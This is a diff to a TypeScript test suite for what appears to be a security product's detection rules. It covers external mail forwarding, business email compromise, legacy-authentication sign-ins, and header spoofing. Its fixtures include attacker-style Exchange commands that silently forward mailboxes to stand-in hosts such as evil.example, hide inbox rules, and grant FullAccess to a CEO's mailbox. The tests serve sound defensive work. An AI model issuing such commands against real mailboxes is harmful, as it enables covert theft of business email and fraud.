@@ -21361,8 +21361,19 @@ function goCaseWords(src: string, probe: string): string[] {
   const bAt = bec.indexOf('name: "Business Email Compromise Setup"');
   const bm = /operator: "regex", value: "((?:[^"\\]|\\.)*)"/.exec(bec.slice(bAt, bec.indexOf("ruleLogic", bAt)));
   const bLen = (JSON.parse('"' + (bm?.[1] ?? "") + '"') as string).replace(/^\(\?[imsx]+\)/i, "").length;
-  ok(bLen > 450 && bLen <= 500,
-    `891: …and Business Email Compromise Setup sits at ${bLen} of 500, which is why the parameters went into a rule of their own`);
+  // WHAT THIS ASSERTION USED TO SAY, and why it is written differently now. It
+  // read `bLen > 450`, pinning the rule at the 491 it happened to stand at.
+  // That is a pin on a NUMBER, and it failed on a fix: the forwarding branches
+  // moved out of this rule (a forward to a colleague was raising a CRITICAL
+  // against the employee) and it came down to 450.
+  //
+  // The claim worth keeping is not the number, it is the CONSEQUENCE: the
+  // transport-rule parameters cannot be merged back into this rule without
+  // breaching the 500-character cap, which drops the condition at runtime and
+  // disables the whole rule silently. Asserted as that, so it survives the
+  // rule changing size and still fails if somebody merges them.
+  ok(bLen <= 500 && bLen + 75 > 500,
+    `891: …and Business Email Compromise Setup sits at ${bLen} of 500, so the transport-rule parameters (~75 chars) still cannot be merged back into it`);
 
   // ── ProxyShell: every branch used to require the LOG to name the exploit or
   // the CVE. An IIS record of the attack names a URL and nothing else.
@@ -22766,6 +22777,174 @@ function goCaseWords(src: string, probe: string): string[] {
     const m = /const BASELINE = (\d+);/.exec(read("tests/prose-chain-ratchet.test.ts"));
     ok(m !== null && Number(m[1]) <= 342,
       `901: the prose-chain baseline came down with this batch  [${m?.[1] ?? "absent"}]`);
+  }
+}
+
+// ── 902. Business email compromise: a rule named for "External" with no test ──
+//
+// Ten real records were probed against the whole library. The forwarding rules
+// fired on an employee forwarding their own mail to a COLLEAGUE — one of them
+// CRITICAL — while legacy authentication and a three-way SPF/DKIM/DMARC failure
+// raised nothing at all. For a small business, this cluster is how the money
+// actually leaves.
+{
+  const compile902 = (file: string, name: string) => {
+    const src = read(file).replace(/^[ \t]*\/\/[^\n]*$/gm, "");
+    const at = src.indexOf(`name: "${name}"`);
+    ok(at >= 0, `902: the rule "${name}" is in the library`);
+    const blk = src.slice(at, src.indexOf("ruleLogic", at));
+    const pos: RegExp[] = [], neg: RegExp[] = [], srcPos: RegExp[] = [];
+    for (const m of blk.matchAll(/field: "(\w+)", operator: "(not_)?regex", value: "((?:[^"\\]|\\.)*)"/g)) {
+      const cleaned = (JSON.parse('"' + m[3] + '"') as string).replace(/^\(\?[imsx]+\)/i, "");
+      ok(cleaned.length <= 500, `902: "${name}" stays inside the 500-char cap  [${cleaned.length}]`);
+      if (m[1] === "source") srcPos.push(new RegExp(cleaned, "i"));
+      else (m[2] ? neg : pos).push(new RegExp(cleaned, "i"));
+    }
+    return {
+      pos, neg, srcPos,
+      fires: (l: string, source = "o365-exchange") =>
+        pos.length > 0 && pos.every((r) => r.test(l)) && !neg.some((r) => r.test(l))
+        && srcPos.every((r) => r.test(source)),
+    };
+  };
+  const fw = compile902("server/rules/pack02-cloud-security-rules.ts", "Email Forwarding Rule Created to External Domain");
+  const be = compile902("server/rules/pack10-industry-vertical-manufacturing.ts", "Business Email Compromise Setup");
+  const la = compile902("server/rules/pack04-security-tools-abuse.ts", "MFA Bypass Using Legacy Authentication Protocol");
+  const sp = compile902("server/rules/pack11-cryptocurrency-blockchain-security.ts", "Email Header Spoofing Detection");
+
+  // ── THE FALSE POSITIVE THE NAME ITSELF DISOWNED.
+  const INTERNAL = "New-InboxRule by jdoe@contoso.com Name=To my assistant ForwardTo=assistant@contoso.com";
+  for (const [line, want, why] of [
+    ["New-InboxRule by jdoe@contoso.com Name=. ForwardTo=attacker@evil.example DeleteMessage=True StopProcessingRules=True", true,
+      "a rule forwarding to a domain that is not the actor's own"],
+    ["Set-Mailbox by attacker@contoso.com Identity=ceo@contoso.com ForwardingSmtpAddress=smtp:attacker@evil.example DeliverToMailboxAndForward=False", true,
+      "the CEO's mailbox silently forwarded off-domain by somebody else"],
+    ["New-InboxRule Name=x ForwardTo=attacker@gmail.com", true,
+      "a consumer mail host, which is external whether or not the actor's address is in the line"],
+    [INTERNAL, false,
+      "forwarding to a COLLEAGUE — the rule is named `to External Domain` and was alerting on this"],
+    ["Set-Mailbox by admin@contoso.com Identity=jdoe@contoso.com ForwardingSmtpAddress=smtp:jdoe.archive@contoso.com", false,
+      "…and an internal archive forward set by an administrator"],
+    ["New-InboxRule by jdoe@contoso.com Name=Newsletters MoveToFolder=Reading SubjectContainsWords=newsletter", false,
+      "an ordinary filing rule"],
+  ] as Array<[string, boolean, string]>) {
+    ok(fw.fires(line) === want, `902: the external-forward rule ${want ? "fires on" : "stays quiet on"} ${why}`);
+  }
+  // The comparison is between the two domains in the record, not against a
+  // hardcoded one. `@(?!corp\.|company\.)` was removed from this rule as a
+  // guess at the customer's name and must not come back in any spelling.
+  {
+    const body = fw.pos.map((r) => r.source).join("\n");
+    ok(/\\2/.test(body),
+      "902: …and the externality test is a BACKREFERENCE to the actor's own domain, so it needs no guess about the customer");
+    ok(!/\(\?!(corp|company|contoso)/.test(body),
+      "902: …and no hardcoded customer domain has crept back in");
+    // The capture must be pinned, or a greedy group backtracks to `contoso.co`,
+    // leaves the `m` to the filler, and the rule matches its own domain as
+    // foreign. That version passed every other assertion here.
+    ok(/\(\?!\[A-Za-z0-9\.-\]\)/.test(body),
+      "902: …and the captured domain is pinned at its boundary, because a short capture makes the comparison always succeed");
+  }
+  // The Google Workspace event, which needs BOTH the branch and the source gate.
+  ok(fw.fires("email_forwarding_out_of_domain by jdoe@contoso.com", "gworkspace-user_accounts"),
+    "902: …and Google Workspace's own out-of-domain event fires, folded in from the withdrawn rule");
+  ok(fw.srcPos.length > 0 && fw.srcPos.every((r) => r.test("gworkspace-user_accounts")),
+    "902: …which needed the SOURCE gate widened too — it rejected the record before the message was read");
+
+  for (const [line, want, why] of [
+    ["New-InboxRule by jdoe@contoso.com Name=. ForwardTo=attacker@evil.example DeleteMessage=True", true,
+      "the rule that hides itself, which is this rule's half of the technique"],
+    ["New-InboxRule by jdoe@contoso.com Name=.. MoveToFolder=RSS Feeds MarkAsRead=true", true,
+      "…and mail filed into RSS Feeds where nobody looks"],
+    ["Add-MailboxPermission by attacker@contoso.com Identity=ceo@contoso.com AccessRights=FullAccess", true,
+      "…and a mailbox handed to another account outright, which a 60-character window fell two characters short of"],
+    ["Set-Mailbox by attacker@contoso.com Identity=ceo@contoso.com ForwardingSmtpAddress=smtp:attacker@evil.example", false,
+      "a plain external forward, which the rule above now owns alone"],
+    // THE RECORD THAT NAMES NO ACTOR. A raw Exchange audit line has no
+    // `by <who>@<domain>`, so the rule above has nothing to compare the
+    // destination against and correctly cannot judge it. This line states a
+    // different fact that needs no comparison — the owner keeps NO COPY — and
+    // that is hiding, which is this rule's half. The efficacy suite caught the
+    // gap when the forwarding branches first moved out.
+    ["Set-Mailbox jdoe -ForwardingSmtpAddress attacker@evil.tld -DeliverToMailboxAndForward $false", true,
+      "forwarding set with no copy retained, on a record that names no actor to compare domains with"],
+    ["Set-Mailbox by admin@contoso.com Identity=jdoe@contoso.com ForwardingSmtpAddress=smtp:jdoe.archive@contoso.com", false,
+      "…while an internal archive forward that keeps the copy stays quiet here too"],
+    [INTERNAL, false, "…and forwarding to a colleague, which raised a CRITICAL naming the employee"],
+  ] as Array<[string, boolean, string]>) {
+    ok(be.fires(line) === want, `902: the BEC-setup rule ${want ? "fires on" : "stays quiet on"} ${why}`);
+  }
+
+  for (const [line, want, why] of [
+    ["OK sign-in: jdoe@contoso.com via Office 365 Exchange Online clientApp=IMAP4", true,
+      "a SUCCESSFUL IMAP4 sign-in — the protocol has nowhere to put a second factor"],
+    ["OK sign-in: svc@contoso.com via unknown clientApp=SMTP Auth", true, "…and authenticated SMTP"],
+    ["OK sign-in: jdoe@contoso.com via Office 365 clientApp=Other clients", true,
+      "…and Entra's catch-all for everything speaking no modern protocol"],
+    ['{"clientAppUsed": "POP3", "userPrincipalName": "jdoe@contoso.com"}', true,
+      "…and the raw record, which a positive condition is widened to"],
+    ["FAILED sign-in: jdoe@contoso.com via Office 365 clientApp=IMAP4 errorCode=50126 (Invalid username or password)", false,
+      "a legacy sign-in that FAILED — nothing was bypassed, and this line said OK until the parser learned to read resultType"],
+    ["OK sign-in: jdoe@contoso.com via Office 365 clientApp=Browser", false, "an ordinary browser sign-in"],
+    ["OK sign-in: jdoe@contoso.com via Office 365 clientApp=Mobile Apps and Desktop clients", false, "…and a modern desktop client"],
+  ] as Array<[string, boolean, string]>) {
+    ok(la.fires(line, "azure-ad") === want, `902: the legacy-auth rule ${want ? "fires on" : "stays quiet on"} ${why}`);
+  }
+
+  for (const [line, want, why] of [
+    ["Authentication-Results: mx.contoso.com; spf=fail (sender IP is 203.0.113.7) smtp.mailfrom=ceo@contoso.com; dkim=none header.d=contoso.com; dmarc=fail action=quarantine header.from=contoso.com", true,
+      "mail claiming to be from the CEO that fails all three checks"],
+    ["Authentication-Results: spf=fail smtp.mailfrom=contoso.com; dkim=fail header.d=contoso.com; dmarc=fail action=reject; compauth=fail reason=001", true,
+      "…and the same in Microsoft's spelling"],
+    ["Authentication-Results: mx.contoso.com; spf=fail (sender IP is 198.51.100.4) smtp.mailfrom=alice@oldhost.example; dkim=pass header.d=oldhost.example; dmarc=pass header.from=oldhost.example", false,
+      "FORWARDED mail — the forwarder breaks SPF and the signature survives, which is why DKIM is read too"],
+    ["Authentication-Results: spf=pass smtp.mailfrom=bounces@lists.example; dkim=fail header.d=contoso.com; dmarc=fail action=none header.from=contoso.com", false,
+      "a MAILING LIST — it rewrites the body so DKIM breaks while its own SPF passes, and DMARC fails on ordinary mail"],
+    // THE CASE THAT MAKES DKIM LOAD-BEARING, and it is here because dropping
+    // that condition left the suite green on behaviour: every other benign line
+    // above is already rejected by SPF or DMARC alone. A bulk sender — the
+    // newsletter tool a small business uses — sends from its own envelope and
+    // signs with its own domain, so SPF fails, DKIM PASSES unaligned, and DMARC
+    // fails. Three-quarters of the way to a spoof, and completely routine.
+    ["Authentication-Results: mx.contoso.com; spf=fail (sender IP is 198.51.100.77) smtp.mailfrom=bounces@sendgrid.net; dkim=pass header.d=sendgrid.net; dmarc=fail action=none header.from=contoso.com", false,
+      "a bulk-mail provider sending for the company: SPF fails, DKIM passes on the PROVIDER's domain, DMARC fails on alignment"],
+    ["Authentication-Results: mx.contoso.com; spf=pass smtp.mailfrom=billing@partner.example; dkim=pass header.d=partner.example; dmarc=pass action=none", false,
+      "ordinary mail from a partner"],
+  ] as Array<[string, boolean, string]>) {
+    ok(sp.fires(line, "postfix/cleanup") === want, `902: the header-spoofing rule ${want ? "fires on" : "stays quiet on"} ${why}`);
+  }
+  ok(sp.pos.length === 3,
+    `902: …and it reads the three results as three separate facts, not one fixed word order  [${sp.pos.length} conditions]`);
+
+  // The withdrawal, declared so the rows are deleted rather than orphaned.
+  {
+    const retired = read("server/outOfBoxRules.ts");
+    ok(!readRuleSource().includes('name: "Suspicious Email Forwarding Rule"'),
+      "902: `Suspicious Email Forwarding Rule` is withdrawn from the rule packs");
+    ok(/"Suspicious Email Forwarding Rule":\s*null/.test(retired),
+      "902: …and declared in RETIRED_RULE_NAMES");
+    // Comment-stripped: this file's own withdrawal note quotes the pattern,
+    // and a check that a string is absent must not be defeated by prose
+    // describing it — nor pass because the prose is what it found.
+    ok(!/@\(\?!company\)/.test(stripComments(readRuleSource())),
+      "902: …and `@(?!company)` — a guess at the customer's own domain — is gone from the library entirely");
+  }
+
+  // The parser half. tests/a-failed-sign-in-must-say-failed.test.ts drives the
+  // real parse; this pins the two reads it depends on, because a rule keyed on
+  // `clientApp=` is inert the moment the composer stops emitting it.
+  {
+    const ad = read("server/parsers/pack02-sonicwall.ts");
+    ok(/const rtFailed = rt !== "" && rt !== "0"/.test(ad),
+      "902: the Entra parser reads `resultType`, so a failure shipped through diagnostic settings is not composed as OK");
+    ok(/clientApp \? ` clientApp=\$\{clientApp\}` : ""/.test(ad),
+      "902: …and carries the protocol the client spoke, dropping the clause when the record has none");
+  }
+
+  {
+    const m = /const BASELINE = (\d+);/.exec(read("tests/prose-chain-ratchet.test.ts"));
+    ok(m !== null && Number(m[1]) <= 340,
+      `902: the prose-chain baseline came down with this batch  [${m?.[1] ?? "absent"}]`);
   }
 }
 
